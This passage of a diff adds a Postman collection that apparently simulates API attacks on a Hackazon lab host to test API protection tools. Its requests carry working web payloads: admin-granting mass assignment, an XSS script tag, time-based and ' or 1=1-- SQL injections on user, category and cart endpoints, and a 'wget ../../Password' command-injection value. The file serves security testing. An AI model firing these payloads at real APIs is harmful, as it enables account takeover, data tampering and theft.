+									"path": [
+										"api",
+										"user",
+										"1"
+									]
+								},
+								"description": "In this Mass Assignment attack, we're trying to assign **permission_type:admin** to gain high privilege access."
+							},
+							"response": []
+						}
+					],
+					"description": "Binding client providing data (e.g. JSON) to data models, without proper filtering of properties based on a whitelist can lead to Mass Assignment. \r\n\r\nExploitation may lead to privilege escalation, data tampering, bypass of security mechanisms, and more.\r\n\r\nAPI protection solutions should identify attackers attempting to escalate privileges, tamper with data, bypass security mechanism, etc. by reporting on additional parameters passed in API calls which might be outside the original definition.\r\n",
+					"event": [
+						{
+							"listen": "prerequest",
+							"script": {
+								"type": "text/javascript",
+								"exec": [
+									""
+								]
+							}
+						},
+						{
+							"listen": "test",
+							"script": {
+								"type": "text/javascript",
+								"exec": [
+									""
+								]
+							}
+						}
+					]
+				},
+				{
+					"name": "Security Misconfiguration",
+					"item": [
+						{
+							"name": "500 Internal Server Error",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 500\", function () {",
+											"    pm.response.to.have.status(500);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "PUT",
+								"header": [
+									{
+										"key": "Content-Type",
+										"value": "application/json; charset=UTF-8",
+										"type": "text"
+									},
+									{
+										"key": "User-Agent",
+										"value": "Dalvik/2.1.0 (Linux; U; Android 9; Android SDK built for x86 Build/PSR1.180720.012)",
+										"type": "text"
+									},
+									{
+										"key": "secful-script",
+										"value": "salt-attack-simulator",
+										"type": "text"
+									}
+								],
+								"body": {
+									"mode": "raw",
+									"raw": "{\n    \"active\": 1,\n    \"created_on\": \"2014-07-31 12:14:27\",\n    \"credit_card\": null,\n    \"credit_card_cvv\": null,\n    \"credit_card_expires\": null,\n    \"email\": \"test_user@example.com\",\n    \"first_name\": \"test' \",\n    \"id\": 1,\n    \"last_login\": \"2014-07-31 15:43:01\",\n    \"last_name\": \"Doe\",\n    \"oauth_provider\": \"\",\n    \"oauth_uid\": \"\",\n    \"password\": null,\n    \"photo\": null,\n    \"recover_passw\": null,\n    \"rest_token\": null,\n    \"user_phone\": \"+1(999) 123-1231\",\n    \"username\": \"{{saltLabHackazonUser}}\"\n    }"
+								},
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/user/1",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"user",
+										"1"
+									]
+								}
+							},
+							"response": []
+						}
+					],
+					"description": "Security misconfiguration is commonly a result of insecure default configurations, incomplete or ad-hoc configurations, open cloud storage, misconfigured HTTP headers, unnecessary HTTP methods, and verbose error messages containing sensitive information.\r\n\r\nDetailed errors can expose sensitive user data and system details that may lead to full server compromise.\r\n\r\nAPI protection solutions should report on gaps and suggest remediation when manipulation attempts are made and the server response does not reject the request.\r\n\r\n\r\n{\"message\":\"Remove excess fields: has_admin_role\",\"code\":400,\"trace\":\"\",\"invalidFields\":{\"active\":1,\"created_on\":\"2014-07-31 12:14:27\",\"credit_card\":null,\"credit_card_cvv\":null,\"credit_card_expires\":null,\"email\":\"******\",\"first_name\":\"******\",\"last_login\":\"2014-07-31 15:43:01\",\"last_name\":\"******\",\"oauth_provider\":\"\",\"oauth_uid\":\"\",\"photo\":null,\"recover_passw\":null,\"rest_token\":null,\"user_phone\":\"+1(999) 123-1231\",\"username\":\"******\",\"has_admin_role\":\"true\",\"password\":\"\"\r\n\r\nExcessive data is included in the response.",
+					"event": [
+						{
+							"listen": "prerequest",
+							"script": {
+								"type": "text/javascript",
+								"exec": [
+									""
+								]
+							}
+						},
+						{
+							"listen": "test",
+							"script": {
+								"type": "text/javascript",
+								"exec": [
+									""
+								]
+							}
+						}
+					]
+				},
+				{
+					"name": "Injections / XSS",
+					"item": [
+						{
+							"name": "Code injection / password retrieval attempt",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 200\", function () {",
+											"    pm.response.to.have.status(200);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "POST",
+								"header": [
+									{
+										"key": "Content-Type",
+										"name": "Content-Type",
+										"value": "application/json",
+										"type": "text"
+									}
+								],
+								"body": {
+									"mode": "raw",
+									"raw": "{\n    \"cart_id\": 169,\n    \"created_at\": \"2020-02-24 17:15:04\",\n    \"id\": 3,\n    \"name\": \"wget ../../Password\",\n    \"price\": 13,\n    \"product_id\": 1,\n    \"qty\": 1,\n    \"updated_at\": \"2020-02-24 17:15:04\"\n}"
+								},
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/cartItems",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"cartItems"
+									]
+								}
+							},
+							"response": []
+						},
+						{
+							"name": "Cross Site Script",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 200\", function () {",
+											"    pm.response.to.have.status(200);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "PUT",
+								"header": [
+									{
+										"key": "Content-Type",
+										"value": "application/json; charset=UTF-8"
+									},
+									{
+										"key": "secful-script",
+										"value": "salt-attack-simulator"
+									},
+									{
+										"key": "User-Agent",
+										"value": "Dalvik/2.1.0 (Linux; U; Android 9; Android SDK built for x86 Build/PSR1.180720.012)"
+									}
+								],
+								"body": {
+									"mode": "raw",
+									"raw": "{\n    \"active\": 1,\n    \"created_on\": \"2014-07-31 12:14:27\",\n    \"credit_card\": null,\n    \"credit_card_cvv\": null,\n    \"credit_card_expires\": null,\n    \"email\": \"test_user@example.com\",\n    \"first_name\": \"test<script>alert(1)</script>\",\n    \"id\": 1,\n    \"last_login\": \"2014-07-31 15:43:01\",\n    \"last_name\": \"Doe\",\n    \"oauth_provider\": \"\",\n    \"oauth_uid\": \"\",\n    \"password\": null,\n    \"photo\": null,\n    \"recover_passw\": null,\n    \"rest_token\": null,\n    \"user_phone\": \"+1(999) 123-1231\",\n    \"username\": \"{{saltLabHackazonUser}}\"\n}"
+								},
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/user/1",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"user",
+										"1"
+									]
+								},
+								"description": "In this Injection attack, we injected an XSS payload."
+							},
+							"response": []
+						},
+						{
+							"name": "Blind SQL Injection Long Response Times",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 200\", function () {",
+											"    pm.response.to.have.status(200);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "GET",
+								"header": [
+									{
+										"key": "secful-script",
+										"value": "salt-attack-simulator",
+										"type": "text"
+									},
+									{
+										"key": "User-Agent",
+										"value": "Dalvik/2.1.0 (Linux; U; Android 9; Android SDK built for x86 Build/PSR1.180720.012)",
+										"type": "text"
+									},
+									{
+										"key": "",
+										"value": "",
+										"type": "text",
+										"disabled": true
+									}
+								],
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/category?page=1&per_page=1000;%20select%20sleep%20(5);",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"category"
+									],
+									"query": [
+										{
+											"key": "page",
+											"value": "1"
+										},
+										{
+											"key": "per_page",
+											"value": "1000;%20select%20sleep%20(5);"
+										}
+									]
+								},
+								"description": "In this Injection attack, we injected an SQLi payload."
+							},
+							"response": []
+						},
+						{
+							"name": "Blind SQL Injection Longer Response Times",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 200\", function () {",
+											"    pm.response.to.have.status(200);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "GET",
+								"header": [
+									{
+										"key": "secful-script",
+										"value": "salt-attack-simulator",
+										"type": "text"
+									},
+									{
+										"key": "User-Agent",
+										"value": "Dalvik/2.1.0 (Linux; U; Android 9; Android SDK built for x86 Build/PSR1.180720.012)",
+										"type": "text"
+									},
+									{
+										"key": "",
+										"value": "",
+										"type": "text",
+										"disabled": true
+									}
+								],
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/category?page=1&per_page=1000;%20select%20sleep%20(10);",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"category"
+									],
+									"query": [
+										{
+											"key": "page",
+											"value": "1"
+										},
+										{
+											"key": "per_page",
+											"value": "1000;%20select%20sleep%20(10);"
+										}
+									]
+								},
+								"description": "In this Injection attack, we injected an SQLi payload."
+							},
+							"response": []
+						},
+						{
+							"name": "SQL Injection 500 Server Error",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 500\", function () {",
+											"    pm.response.to.have.status(500);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"protocolProfileBehavior": {
+								"disableBodyPruning": true
+							},
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "GET",
+								"header": [
+									{
+										"key": "secful-script",
+										"value": "salt-attack-simulator",
+										"type": "text"
+									},
+									{
+										"key": "User-Agent",
+										"value": "Dalvik/2.1.0 (Linux; U; Android 9; Android SDK built for x86 Build/PSR1.180720.012)",
+										"type": "text"
+									},
+									{
+										"key": "",
+										"value": "",
+										"type": "text",
+										"disabled": true
+									}
+								],
+								"body": {
+									"mode": "raw",
+									"raw": ""
+								},
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/category?page=1&per_page=' or 1 = 1)--;",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"category"
+									],
+									"query": [
+										{
+											"key": "page",
+											"value": "1"
+										},
+										{
+											"key": "per_page",
+											"value": "' or 1 = 1)--;"
+										}
+									]
+								},
+								"description": "In this Injection attack, we injected an SQLi payload."
+							},
+							"response": []
+						},
+						{
+							"name": "SQL Injection on user details",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 404\", function () {",
+											"    pm.response.to.have.status(404);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "PUT",
+								"header": [
+									{
+										"key": "Content-Type",
+										"type": "text",
+										"value": "application/json; charset=UTF-8"
+									},
+									{
+										"key": "User-Agent",
+										"type": "text",
+										"value": "Dalvik/2.1.0 (Linux; U; Android 9; Android SDK built for x86 Build/PSR1.180720.012)"
+									},
+									{
+										"key": "secful-script",
+										"type": "text",
+										"value": "salt-attack-simulator"
+									}
+								],
+								"body": {
+									"mode": "raw",
+									"raw": "{\n    \"active\": 1,\n    \"created_on\": \"2014-07-31 12:14:27\",\n    \"credit_card\": null,\n    \"credit_card_cvv\": null,\n    \"credit_card_expires\": null,\n    \"email\": \"test_user@example.com\",\n    \"first_name\": \"test\",\n    \"id\": 1,\n    \"last_login\": \"2014-07-31 15:43:01\",\n    \"last_name\": \"Doe\",\n    \"oauth_provider\": \"\",\n    \"oauth_uid\": \"\",\n    \"password\": null,\n    \"photo\": null,\n    \"recover_passw\": null,\n    \"rest_token\": null,\n    \"user_phone\": \"+1(999) 123-1231\",\n    \"username\": \"{{saltLabHackazonUser}}\"\n}"
+								},
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/user/1' or 1=1--",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"user",
+										"1' or 1=1--"
+									]
+								},
+								"description": "In this Injection attack, we injected an SQLi payload."
+							},
+							"response": []
+						},
+						{
+							"name": "SQL injection on delete cart id",
+							"event": [
+								{
+									"listen": "prerequest",
+									"script": {
+										"exec": [
+											"var saltLabHackazonHost = pm.environment.get(\"saltLabHackazonHost\")",
+											"var authzToken = pm.environment.get(\"authzToken\")",
+											"",
+											"pm.sendRequest({",
+											"    url: 'https://'+saltLabHackazonHost+'/api/cart/my?uid=9dtpkgm8p0tm4hqnooejj5qk33',",
+											"    method: 'GET',",
+											"    header: {",
+											"        'Authorization': authzToken",
+											"    },",
+											"",
+											"}, function (err, res) {",
+											"    if (err) throw new Error(err);",
+											"    var jsonData = JSON.parse(res.text());",
+											"    pm.environment.set(\"cartId\", jsonData.id)",
+											"    ",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								},
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 404\", function () {",
+											"    pm.response.to.have.status(404);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "DELETE",
+								"header": [
+									{
+										"key": "Content-Type",
+										"name": "Content-Type",
+										"type": "text",
+										"value": "application/json"
+									},
+									{
+										"key": "User-Agent",
+										"type": "text",
+										"value": "{{$randomUserAgent}}"
+									},
+									{
+										"key": "secful-script",
+										"value": "salt-attack-simulator",
+										"type": "text"
+									}
+								],
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/cart/{{cartId}}'or 1=1--",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"cart",
+										"{{cartId}}'or 1=1--"
+									]
+								},
+								"description": "In this Injection attack, we injected an SQLi payload."
+							},
+							"response": []
+						}
+					],
+					"event": [
+						{
+							"listen": "prerequest",
+							"script": {
+								"type": "text/javascript",
+								"exec": [
+									""
+								]
+							}
+						},
+						{
+							"listen": "test",
+							"script": {
+								"type": "text/javascript",
+								"exec": [
+									""
+								]
+							}
+						}
+					]
+				}
+			],
+			"event": [
+				{
+					"listen": "prerequest",
+					"script": {
+						"type": "text/javascript",
+						"exec": [
+							"pm.request.headers.add({key: 'secful-script', value: 'salt-attack-simulator' })"
+						]
+					}
+				},
+				{
+					"listen": "test",
+					"script": {
+						"type": "text/javascript",
+						"exec": [
+							""
+						]
+					}
+				}
+			]
+		}
+	],
+	"event": [
+		{
+			"listen": "prerequest",
+			"script": {
+				"type": "text/javascript",
+				"exec": [
+					"var saltLabHackazonHost = pm.environment.get(\"saltLabHackazonHost\");",
+					"var saltLabHackazonUser = pm.environment.get(\"saltLabHackazonUser\");",
+					"var saltLabHackazonPW = pm.environment.get(\"saltLabHackazonPW\");",
+					"var authPlain = saltLabHackazonUser+':'+saltLabHackazonPW;",
+					"var authEncoded = CryptoJS.enc.Base64.stringify(CryptoJS.enc.Utf8.parse(authPlain));",
+					"pm.sendRequest({",
+					"    url: 'https://'+saltLabHackazonHost+'/api/auth',",
+					"    method: 'GET',",
+					"    header: 'Authorization: Basic '+authEncoded,",
+					"   ",
+					"}, function (err, res) {",
+					"   var data = res.json();",
+					"   pm.environment.set('authzToken', 'Token ' +data.token);",
+					"});",
+					"",
+					"",
+					"var orderArr = [\"8\",",
+					"                \"9\",",
+					"                \"10\",",
+					"                \"11\",",
+					"                \"12\",",
+					"                \"13\"]; ",
+					"ranOrder = orderArr[Math.floor(Math.random() * orderArr.length)]",
+					"console.log(ranOrder)",
+					"pm.environment.set(\"ranOrder\", ranOrder);",
+					"",
+					"var paymentArr = [\"wire transfer\",",
+					"                \"creditcard\",",
+					"                \"paypal\"]; ",
+					"ranPayment = paymentArr[Math.floor(Math.random() * paymentArr.length)]",
+					"console.log(ranOrder)",
+					"pm.environment.set(\"ranPayment\", ranPayment);",
+					"",
+					"",
+					"var shippingArr = [\"express\",",
+					"                \"collect\",",
+					"                \"mail\"]; ",
+					"ranShipping = shippingArr[Math.floor(Math.random() * shippingArr.length)]",
+					"console.log(ranOrder)",
+					"pm.environment.set(\"ranShipping\", ranShipping);",
+					"",
+					"",
+					"var addressTypes = [\"billing\",",
+					"                \"shipping\"]; ",
+					"ranAddressType = addressTypes[Math.floor(Math.random() * addressTypes.length)]",
+					"console.log(ranOrder)",
+					"pm.environment.set(\"ranAddressType\", ranAddressType);",
+					"",
+					"",
+					"var digitsArr = [\"1\",",
+					"                \"2\",",
+					"                \"3\",",
+					"                \"4\",",
+					"                \"5\",",
+					"                \"6\",",
+					"                \"7\",",
+					"                \"8\",",
+					"                \"9\",",
+					"                \"13\",",
+					"                \"10\",",
+					"                \"11\",",
+					"                \"12\",",
+					"                \"14\",",
+					"                \"15\",",
+					"                \"16\",",
+					"                \"17\",",
+					"                \"18\",",
+					"                \"19\",",
+					"                \"20\",",
+					"                \"21\",",
+					"                \"22\",",
+					"                \"23\",",
+					"                \"24\",",
+					"                \"25\",",
+					"                \"26\",",
+					"                \"27\",",
+					"                \"28\",",
+					"                \"29\",",
+					"                \"30\",",
+					"                \"31\",",
+					"                \"32\"]; ",
+					"",
+					"ranDigits = digitsArr[Math.floor(Math.random() * digitsArr.length)]",
+					"console.log(ranDigits)",
+					"pm.environment.set(\"ranDigits\", ranDigits);",
+					""
+				]
+			}
+		},
+		{
+			"listen": "test",
+			"script": {
+				"type": "text/javascript",
+				"exec": [
+					""
+				]
+			}
+		}
+	]
+}
